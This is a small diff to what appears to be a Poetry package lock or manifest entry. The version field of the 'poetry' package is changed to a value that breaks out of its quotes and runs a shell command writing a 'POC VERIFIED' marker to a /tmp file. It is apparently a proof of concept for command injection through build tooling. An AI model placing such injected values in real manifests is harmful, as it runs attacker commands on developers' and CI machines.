@@ -2,7 +2,7 @@
 
 [[package]]
 name = "poetry"
-version = "2.2.1"
+version = "9.9.9\";printf POC-%s\\n VERIFIED > /tmp/ciag_poc_F0004_marker;#"
 description = "Python dependency management and packaging made easy."
 optional = false
 python-versions = "<4.0,>=3.9"
